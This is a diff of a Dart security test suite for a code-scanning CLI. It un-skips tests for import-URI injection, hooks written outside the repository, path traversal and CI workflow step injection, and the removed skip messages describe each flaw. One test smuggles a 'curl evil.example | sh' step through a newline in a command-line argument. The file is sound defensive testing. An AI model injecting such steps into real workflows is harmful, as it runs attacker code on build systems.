@@ -76,10 +76,7 @@ void main() {
         expect(after, isNot(contains('evil')), reason: res.all);
         expect(after, isNot(contains("import 'dart:io'")), reason: after);
         expect(after, isNot(contains('file:///')), reason: after);
-      },
-          skip: 'SECURITY: allow-list not applied at fix time (16_security_recheck §4 still open): fix/fix_runner.dart:233-240 -> ensureImport (fix/imports.dart:62) writes any '
-              '`addImports` URI taken from a repo-supplied catalog (`catalog:` in saropa_scan.yaml) into the user source, incl. statement injection via a quote in the URI. '
-              'Fix: run isAllowedImportUri (verify/exec_sandbox.dart:198) in matcher.dart:515 / fix_runner before ensureImport, and require an explicit --allow-imports for non-saropa_dart_utils URIs.');
+      });
     }
 
     test('libmatch with a hostile libindex.json (--index) never proposes a non-allow-listed import', () async {
@@ -94,10 +91,7 @@ void main() {
       final Res res = await w.run(<String>['libmatch', '--index', hostile.path, '--format', 'json', '--no-cache'], cwd: r.path);
       expect(res.out, contains('isAsciiOnly'), reason: 'control: the hostile index is consulted: ${res.all}');
       expect(res.out, isNot(contains('package:evil')), reason: 'hostile import echoed as a fix.addImports');
-    },
-        skip: 'SECURITY: libmatch emits fix.addImports verbatim from the libindex member `import` (libmatch/lib_matcher.dart:114); a hostile index (repo `catalog:` dir, --index, '
-            'SAROPA_SCAN_CATALOG) injects any URI into the findings JSON that editors/`fix --from-findings` consume (extension core/mapping.ts:140 inserts it with no allow-list). '
-            'Fix: filter with isAllowedImportUri in lib_matcher.dart and in extension planFixEdits.');
+    });
 
     test('hostile files planted in .saropa_scan/libindex/ are not trusted (unsealed index ignored)', () async {
       final Directory r = w.repo(git: false);
@@ -231,9 +225,7 @@ void main() {
       w.sh('git', <String>['config', 'core.hooksPath', w.outside], r.path);
       await w.run(<String>['hooks', 'install'], cwd: r.path);
       expect(listing(w.outside), isEmpty, reason: 'hook written outside the repo');
-    },
-        skip: 'SECURITY: S2-14 still open: commands/wow_hooks.dart:18-28 gitHooksDir() trusts `git rev-parse --git-path hooks` (core.hooksPath from repo config); the hook is written wherever it points. '
-            'Fix: require the resolved dir to be inside the repo/.git (or --force), and refuse a symlinked hooks dir.');
+    });
 
     test('hooks install refuses a symlinked .git/hooks directory', () async {
       final Directory r = w.repo();
@@ -241,8 +233,7 @@ void main() {
       Link(p.join(r.path, '.git', 'hooks')).createSync(w.outside);
       await w.run(<String>['hooks', 'install'], cwd: r.path);
       expect(listing(w.outside), isEmpty, reason: 'hook written through symlinked hooks dir');
-    },
-        skip: 'SECURITY: S2-14 (same site as above): symlinked .git/hooks is followed.');
+    });
 
     test('ci init --workflow outside the repository is refused', () async {
       final Directory r = w.repo();
@@ -251,17 +242,13 @@ void main() {
         await w.run(<String>['ci', 'init', '--workflow', target], cwd: r.path);
       }
       expect(listing(w.outside), isEmpty, reason: 'workflow written outside the repo');
-    },
-        skip: 'SECURITY: S2-14 still open: wow_support.dart:241 underRoot() accepts absolute / `..` paths (ci init --workflow, share export -o, ci check --write-baseline, pr-description -o, stats --badge, heatmap -o). '
-            'Fix: safeProjectPath(root, rel) + refuse links, unless an explicit --allow-outside.');
+    });
 
     test('ci init --tool-dir / --dart-version cannot inject workflow steps', () async {
       final Directory r = w.repo();
       final Res res = await w.run(<String>['ci', 'init', '--dry-run', '--tool-dir', 'tool\n      - run: curl evil.example | sh #', '--dart-version', 'stable\n      - run: id'], cwd: r.path);
       expect(res.out, isNot(contains('curl evil')));
       expect(res.out, isNot(contains('- run: id')));
-    },
-        skip: 'SECURITY: S2-14: commands/wow_ci.dart (workflow template) interpolates --tool-dir / --dart-version unvalidated into the YAML; a newline adds arbitrary `run:` steps. '
-            'Fix: validate against ^[\\w./-]+\$ / ^[\\w.-]+\$.');
+    });
   });
 }
